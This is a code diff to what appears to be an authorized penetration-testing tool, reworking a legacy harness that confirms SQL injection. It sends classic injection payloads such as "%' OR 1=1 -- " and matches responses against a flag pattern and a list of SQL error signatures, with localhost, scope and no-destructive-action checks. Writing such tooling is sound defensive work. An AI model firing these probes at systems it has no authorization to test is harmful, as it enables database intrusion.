@@ -1,11 +1,25 @@
+"""
+Legacy local SQLi harness and shared lightweight HTTP exchange helpers.
+
+``run_local_sqli_agent`` is a deprecated legacy benchmark/unit-test harness
+helper retained only for backwards compatibility. Production assessments use
+``ravage.agent_core.ai_agent.run_ai_web_agent`` and the unified graph
+orchestrator in ``ravage.agent_core.autonomous_graph.entrypoint``.
+
+``HttpExchange`` and ``UrllibHttpClient`` remain active shared utilities
+(for example, imported by ``ravage.benchmark`` and test fixtures).
+"""
+
 from __future__ import annotations
 
+import html
 import json
 import re
 import sqlite3
 import urllib.error
 import urllib.parse
 import urllib.request
+import warnings
 from dataclasses import dataclass
 from pathlib import Path
 from typing import IO, Protocol
@@ -18,10 +32,29 @@ from ravage.dry_run import (
     discover_bwapp_routes,
     parse_openapi_routes,
 )
+from ravage.run_data.brief import load_engagement_brief
 
 HTTP_OK = 200
 _REDIRECT_CODES = {301, 302, 303, 307, 308}
 _MAX_REDIRECTS = 5
+_FLAG_PATTERN = re.compile(r"(?i)\bflag\{[^}]+\}")
+_SQL_ERROR_PATTERN = re.compile(
+    r"(?i)("
+    r"you have an error in your sql syntax"
+    r"|sqlite3\.operationalerror"
+    r"|unrecognized token"
+    r"|syntax error at or near"
+    r"|unterminated quoted string"
+    r"|unclosed quotation mark"
+    r"|pg_query\("
+    r"|psycopg2\."
+    r"|mysql_fetch"
+    r"|mariadb server version"
+    r"|ora-\d{5}"
+    r"|odbc.*sql"
+    r"|sqlstate\["
+    r")"
+)
 
 
 @dataclass(frozen=True)
@@ -238,6 +271,19 @@ def run_local_sqli_agent(
     target_url: str,
     settings: LocalAgentSettings,
 ) -> None:
+    """
+    Legacy benchmark harness helper for deterministic SQLi probe verification.
+
+    Deprecated for production security assessments; use
+    ``ravage.agent_core.ai_agent.run_ai_web_agent`` or
+    ``ravage.agent_core.autonomous_graph.entrypoint`` instead.
+    """
+    warnings.warn(
+        "run_local_sqli_agent is a legacy benchmark harness helper; use "
+        "ravage.agent_core.ai_agent.run_ai_web_agent for production assessments",
+        DeprecationWarning,
+        stacklevel=2,
+    )
     if not settings.allow_remote_target and not target_url.startswith(
         ("http://127.", "http://localhost")
     ):
@@ -248,6 +294,8 @@ def run_local_sqli_agent(
         if target_url not in text:
             raise ValueError("target URL must be listed in engagement scope")
 
+    if load_engagement_brief(brief_path).roe.no_destructive_actions:
+        raise ValueError("no_destructive_actions prohibits this active SQLi runner")
     stdout = settings.stdout
     client = settings.http_client or UrllibHttpClient(target_url=target_url)
     if stdout is not None:
@@ -262,19 +310,28 @@ def run_local_sqli_agent(
         stdout.write("[state] exploit_started\n")
     payload = _confirm_route_sqli(client, target_url, route, stdout)
     if stdout is not None:
-        stdout.write("[finding] confirmed sql_injection\n")
-        if payload["proof"]["impact_description"] == "Confirmed SQL injection by flag_disclosure.":
-            stdout.write("[proof] flag_disclosure\n")
-        stdout.write("[done] confirmed_findings=1\n")
+        if payload is not None:
+            stdout.write("[finding] confirmed sql_injection\n")
+            proof = payload.get("proof")
+            if (
+                isinstance(proof, dict)
+                and proof.get("impact_description")
+                == "Confirmed SQL injection by flag_disclosure."
+            ):
+                stdout.write("[proof] flag_disclosure\n")
+            stdout.write("[done] confirmed_findings=1\n")
+        else:
+            stdout.write("[done] confirmed_findings=0\n")
 
     if settings.db_path is not None:
         settings.db_path.parent.mkdir(parents=True, exist_ok=True)
         with sqlite3.connect(settings.db_path) as conn:
             conn.execute("CREATE TABLE IF NOT EXISTS findings (status TEXT, payload_json TEXT)")
-            conn.execute(
-                "INSERT INTO findings(status, payload_json) VALUES (?, ?)",
-                ("confirmed", json.dumps(payload, sort_keys=True)),
-            )
+            if payload is not None:
+                conn.execute(
+                    "INSERT INTO findings(status, payload_json) VALUES (?, ?)",
+                    ("confirmed", json.dumps(payload, sort_keys=True)),
+                )
 
 
 def _discover_bwapp_sqli_route(
@@ -344,36 +401,92 @@ def _discover_openapi_sqli_route(
     )
 
 
+def _normalize_reflection(body: str, probe_value: str) -> str:
+    """Strip raw and HTML-escaped probe input so simple reflection is not mistaken for SQLi."""
+    normalized = body
+    for token in (probe_value, html.escape(probe_value, quote=True), urllib.parse.quote(probe_value)):
+        if token:
+            normalized = normalized.replace(token, "")
+    return normalized
+
+
 def _confirm_route_sqli(
     client: _HttpClient,
     target_url: str,
     route: RouteProbe,
     stdout: IO[str] | None,
-) -> dict[str, object]:
+) -> dict[str, object] | None:
     base_url = target_url.rstrip("/") + "/"
     path = route.path.split("?", 1)[0]
     endpoint_url = urllib.parse.urljoin(base_url, path.lstrip("/"))
     param_name = route.params[0].name if route.params else "q"
-    response_final: str
-    if route.method == "POST":
-        response = client.post_json(endpoint_url, {param_name: "private' -- "})
-        response_final = response.body
-        if stdout is not None:
-            stdout.write(f"[tool:http_post_json] POST {endpoint_url} json_keys={param_name}\n")
-    else:
-        query_url = endpoint_url + "?" + urllib.parse.urlencode({param_name: "%' OR 1=1 -- "})
-        response = client.get(query_url)
-        response_final = response.body
-    flag_disclosed = bool(re.search(r"(?i)\bflag\{[^}]+\}", response_final))
-    impact = (
-        "Confirmed SQL injection by flag_disclosure."
-        if flag_disclosed
-        else "Confirmed SQL injection by boolean_response_delta."
+
+    def _probe(value: str, *, log_post: bool = False) -> HttpExchange:
+        if route.method == "POST":
+            exchange = client.post_json(endpoint_url, {param_name: value})
+            if log_post and stdout is not None:
+                stdout.write(f"[tool:http_post_json] POST {endpoint_url} json_keys={param_name}\n")
+            return exchange
+        query_url = endpoint_url + "?" + urllib.parse.urlencode({param_name: value})
+        return client.get(query_url)
+
+    baseline_value = "baseline"
+    true_value = "private' -- " if route.method == "POST" else "%' OR 1=1 -- "
+    false_value = "definitely-missing' -- " if route.method == "POST" else "%' AND 1=2 -- "
+    error_value = "'"
+
+    baseline_resp = _probe(baseline_value)
+    true_resp = _probe(true_value, log_post=True)
+    false_resp = _probe(false_value)
+    error_resp = _probe(error_value)
+
+    flag_disclosed = (
+        true_resp.status_code is not None
+        and bool(_FLAG_PATTERN.search(true_resp.body))
+        and not bool(_FLAG_PATTERN.search(baseline_resp.body))
     )
-    return {
-        "endpoint": {"url": endpoint_url, "params": [{"name": param_name}]},
-        "proof": {
-            "impact_description": impact,
-            "response_final": response_final,
-        },
-    }
+    if flag_disclosed:
+        return {
+            "endpoint": {"url": endpoint_url, "params": [{"name": param_name}]},
+            "proof": {
+                "impact_description": "Confirmed SQL injection by flag_disclosure.",
+                "response_final": true_resp.body,
+            },
+        }
+
+    norm_baseline = _normalize_reflection(baseline_resp.body, baseline_value)
+    norm_true = _normalize_reflection(true_resp.body, true_value)
+    norm_false = _normalize_reflection(false_resp.body, false_value)
+    boolean_delta = (
+        true_resp.status_code == HTTP_OK
+        and true_resp.error is None
+        and false_resp.status_code == HTTP_OK
+        and false_resp.error is None
+        and norm_true != norm_false
+        and norm_true != norm_baseline
+        and len(norm_true) > len(norm_false)
+    )
+    if boolean_delta:
+        return {
+            "endpoint": {"url": endpoint_url, "params": [{"name": param_name}]},
+            "proof": {
+                "impact_description": "Confirmed SQL injection by boolean_response_delta.",
+                "response_final": true_resp.body,
+            },
+        }
+
+    sql_error_observed = (
+        error_resp.status_code is not None
+        and bool(_SQL_ERROR_PATTERN.search(error_resp.body))
+        and not bool(_SQL_ERROR_PATTERN.search(baseline_resp.body))
+    )
+    if sql_error_observed:
+        return {
+            "endpoint": {"url": endpoint_url, "params": [{"name": param_name}]},
+            "proof": {
+                "impact_description": "Confirmed SQL injection by sql_error_signature.",
+                "response_final": error_resp.body,
+            },
+        }
+
+    return None
